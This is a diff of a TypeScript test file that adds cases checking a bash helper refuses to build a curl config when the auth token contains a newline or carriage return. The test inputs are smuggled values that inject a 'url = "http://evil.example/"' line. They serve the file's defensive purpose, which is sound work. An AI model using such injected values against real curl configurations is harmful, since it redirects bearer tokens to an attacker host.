@@ -60,8 +60,8 @@ exec /usr/bin/sed "$@"
 
 afterAll(() => { rmSync(work, { recursive: true, force: true }) })
 
-function run(harness: string, env: Record<string, string> = {}) {
-  const r = spawnSync('bash', ['-c', harness], {
+function run(harness: string, env: Record<string, string> = {}, shell = 'bash') {
+  const r = spawnSync(shell, ['-c', harness], {
     encoding: 'utf8',
     timeout: 20_000,
     env: { ...process.env, PATH: `${bin}:${process.env.PATH}`, TMPDIR: work, AID_AUTH: TOKEN, ...env },
@@ -729,6 +729,52 @@ describe('secrets stay off curl argv (TRDD-X5MVYUTO F2)', () => {
     expect(readdirSync(work).filter(n => n.startsWith('aim-auth.'))).toEqual([])
   })
 
+  // Harness: build the auth args, then call curl ONLY when the build succeeded (as a careful caller would).
+  const AUTH_HARNESS = `source "${HELPER}" >/dev/null 2>&1 || true
+       declare -a a=(); _build_auth_args a; rc=$?; echo rc=$rc
+       if [ $rc -eq 0 ]; then curl -s --max-time 5 "\${a[@]+"\${a[@]}"}" http://127.0.0.1:1/x >/dev/null; fi`
+
+  // Fresh TMPDIR per case, plus a case-private counting curl in front of the shared fake: the shared fake
+  // OVERWRITES argv.txt on every call, so only a per-call line in calls.txt can count calls.
+  const authRun = (aid: string, shell: string) => {
+    for (const f of ['argv.txt', 'config.txt']) rmSync(path.join(work, f), { force: true })
+    const tmp = mkdtempSync(path.join(work, 'auth-tmp-'))
+    const cbin = mkdtempSync(path.join(work, 'auth-bin-'))
+    const calls = path.join(cbin, 'calls.txt')
+    writeFileSync(path.join(cbin, 'curl'), `#!/bin/bash\necho call >> "${calls}"\nexec "${bin}/curl" "$@"\n`)
+    chmodSync(path.join(cbin, 'curl'), 0o755)
+    const r = run(AUTH_HARNESS, { AID_AUTH: aid, TMPDIR: tmp, PATH: `${cbin}:${bin}:${process.env.PATH}` }, shell)
+    const callCount = existsSync(calls) ? readFileSync(calls, 'utf8').trim().split('\n').length : 0
+    return { tmp, callCount, ...r }
+  }
+  // Pinned here: the refusal message and rc=1. "No curl call" and "no aim-auth.* dir" are guaranteed by the
+  // harness itself (curl runs only on rc 0; the EXIT trap removes the dir), so they are not asserted.
+  it('(ad) agent-helper.sh _build_auth_args: LF in AID_AUTH is refused with the message and rc 1', () => {
+    for (const shell of SHELLS) {
+      const r = authRun('tok\nurl = "http://evil.example/"', shell)
+      expect(r.out, shell).toContain('Error: AID_AUTH contains a newline; refusing to build a curl config')
+      expect(r.out, shell).toContain('rc=1')
+    }
+  })
+
+  it('(ae) agent-helper.sh _build_auth_args: bare CR in AID_AUTH is refused with the message and rc 1', () => {
+    for (const shell of SHELLS) {
+      const r = authRun('tok\rurl = "http://evil.example/"', shell)
+      expect(r.out, shell).toContain('Error: AID_AUTH contains a newline; refusing to build a curl config')
+      expect(r.out, shell).toContain('rc=1')
+    }
+  })
+
+  it('(af) positive control: a clean AID_AUTH still writes the config and makes exactly one curl call', () => {
+    for (const shell of SHELLS) {
+      const r = authRun(TOKEN, shell)
+      expect(r.out, shell).toContain('rc=0')
+      expect(readdirSync(r.tmp), `${shell}: no aim-auth.* dir left in the case-private TMPDIR`).toEqual([])
+      expect(r.out, shell).not.toContain('refusing')
+      expect(r.callCount, shell).toBe(1)
+      expect(rd('config.txt'), shell).toContain(`Authorization: Bearer ${TOKEN}`)
+    }
+  })
   it('agent-helper.sh _build_auth_args inside $(...) does not run the parent EXIT trap in the subshell', () => {
     for (const shell of ['/bin/bash', 'bash']) {
       const r = spawnSync(shell, ['-c', `trap 'echo PARENT_TRAP' EXIT
